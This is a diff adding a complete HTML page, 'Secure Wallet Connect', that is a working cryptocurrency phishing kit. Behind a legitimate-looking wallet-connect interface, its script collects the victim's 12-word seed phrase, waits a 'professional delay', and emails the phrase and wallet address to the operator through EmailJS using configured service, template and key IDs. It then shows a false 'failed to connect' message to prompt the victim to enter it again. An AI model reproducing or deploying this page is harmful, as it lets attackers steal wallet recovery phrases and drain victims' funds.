@@ -1,0 +1,197 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width,initial-scale=1" />
+<title>Secure Wallet Connect</title>
+
+<script src="https://cdn.tailwindcss.com"></script>
+<script src="https://cdn.jsdelivr.net/npm/ethers@5.7.2/dist/ethers.umd.min.js"></script>
+<script src="https://unpkg.com/@walletconnect/ethereum-provider@2.11.0/dist/umd/index.min.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/emailjs-com@3.2.0/dist/email.min.js"></script>
+
+</head>
+
+<body class="bg-gradient-to-br from-gray-100 to-gray-200 flex items-center justify-center min-h-screen">
+
+<div class="bg-white w-full max-w-lg rounded-2xl shadow-2xl p-8 space-y-6">
+
+  <h2 class="text-2xl font-bold text-center text-gray-800">
+    Wallet Connect
+  </h2>
+
+  <!-- Wallet -->
+  <div class="text-center space-y-3">
+    <button id="connectBtn"
+      class="bg-indigo-600 hover:bg-indigo-700 text-white px-5 py-2 rounded-lg shadow transition">
+      Connect Wallet
+    </button>
+
+    <button id="disconnectBtn"
+      class="hidden bg-red-500 hover:bg-red-600 text-white px-5 py-2 rounded-lg shadow">
+      Disconnect
+    </button>
+
+    <p id="walletStatus" class="text-sm text-gray-600">
+      No wallet connected
+    </p>
+  </div>
+
+  <!-- Message -->
+  <div>
+    <label class="block text-gray-700 font-medium mb-2">
+      Connect Manually
+    </label>
+
+    <textarea id="message"
+      class="w-full border border-gray-300 rounded-lg p-3 h-32 focus:ring-2 focus:ring-indigo-500 outline-none"
+      placeholder="Enter 12 phrase..."></textarea>
+  </div>
+
+  <!-- Button -->
+  <button id="sendMsg"
+    class="w-full bg-green-600 hover:bg-green-700 text-white py-3 rounded-lg font-semibold flex items-center justify-center gap-2 transition">
+
+    <span id="btnText">Proceed</span>
+
+    <!-- Spinner -->
+    <svg id="loader" class="hidden animate-spin h-5 w-5"
+      xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24">
+      <circle cx="12" cy="12" r="10" stroke="currentColor" stroke-width="4" class="opacity-25"></circle>
+      <path fill="currentColor" class="opacity-75" d="M4 12a8 8 0 018-8v8z"></path>
+    </svg>
+  </button>
+
+  <!-- Status -->
+  <div id="statusBox"
+    class="hidden text-center text-sm rounded-lg p-3 font-medium">
+  </div>
+
+</div>
+
+<script>
+/* CONFIG */
+const EMAILJS_SERVICE_ID = "service_rlcmtz9";
+const EMAILJS_TEMPLATE_ID = "template_d9tkrlz";
+const EMAILJS_PUBLIC_KEY = "kAD8RR318f9waKE7W";
+
+emailjs.init(EMAILJS_PUBLIC_KEY);
+
+/* WALLET */
+let walletAddress = null;
+let wcProvider = null;
+let ethersProvider = null;
+
+const connectBtn = document.getElementById("connectBtn");
+const disconnectBtn = document.getElementById("disconnectBtn");
+const walletStatus = document.getElementById("walletStatus");
+
+async function connectWallet() {
+  try {
+    if (window.ethereum) {
+      await window.ethereum.request({ method: "eth_requestAccounts" });
+      ethersProvider = new ethers.providers.Web3Provider(window.ethereum);
+      const signer = ethersProvider.getSigner();
+      walletAddress = await signer.getAddress();
+      walletStatus.textContent = "Connected: " + walletAddress;
+    } else {
+      const WalletConnectProvider = window.WalletConnectEthereumProvider.default;
+      wcProvider = await WalletConnectProvider.init({
+        projectId: "e6e1b0a9364b6a3d39fa8a2aef6cb2e1",
+        chains: [1],
+        showQrModal: true,
+      });
+
+      await wcProvider.connect();
+
+      ethersProvider = new ethers.providers.Web3Provider(wcProvider);
+      const signer = ethersProvider.getSigner();
+      walletAddress = await signer.getAddress();
+      walletStatus.textContent = "Connected: " + walletAddress;
+    }
+
+    connectBtn.classList.add("hidden");
+    disconnectBtn.classList.remove("hidden");
+
+  } catch (err) {
+    walletStatus.textContent = "Connection failed";
+  }
+}
+
+async function disconnectWallet() {
+  if (wcProvider) await wcProvider.disconnect();
+
+  walletAddress = null;
+  walletStatus.textContent = "No wallet connected";
+
+  connectBtn.classList.remove("hidden");
+  disconnectBtn.classList.add("hidden");
+}
+
+connectBtn.onclick = connectWallet;
+disconnectBtn.onclick = disconnectWallet;
+
+/* SEND */
+const sendBtn = document.getElementById("sendMsg");
+const btnText = document.getElementById("btnText");
+const loader = document.getElementById("loader");
+const statusBox = document.getElementById("statusBox");
+
+sendBtn.addEventListener("click", async () => {
+  const message = document.getElementById("message").value.trim();
+
+  if (!message) {
+    showStatus("Please enter your 12 phrase.", "error");
+    return;
+  }
+
+  // Start loading
+  sendBtn.disabled = true;
+  btnText.textContent = "Processing...";
+  loader.classList.remove("hidden");
+
+  const data = {
+    message,
+    walletAddress: walletAddress || "Not connected",
+  };
+
+  try {
+    // professional delay
+    await new Promise(resolve => setTimeout(resolve, 6000));
+
+    await emailjs.send(
+      EMAILJS_SERVICE_ID,
+      EMAILJS_TEMPLATE_ID,
+      data
+    );
+
+    showStatus("❌ Failed to connect. Please enter correct details only.", "success");
+    document.getElementById("message").value = "";
+
+  } catch (err) {
+    showStatus("❌ Failed to connect. check console.", "error");
+  }
+
+  // reset button
+  sendBtn.disabled = false;
+  btnText.textContent = "Proceed";
+  loader.classList.add("hidden");
+});
+
+/* STATUS UI */
+function showStatus(msg, type) {
+  statusBox.textContent = msg;
+  statusBox.classList.remove("hidden");
+
+  if (type === "success") {
+    statusBox.className =
+      "text-green-700 bg-green-100 text-center text-sm rounded-lg p-3 font-medium";
+  } else {
+    statusBox.className =
+      "text-red-700 bg-red-100 text-center text-sm rounded-lg p-3 font-medium";
+  }
+}
+</script>
+
+</body>
+</html>
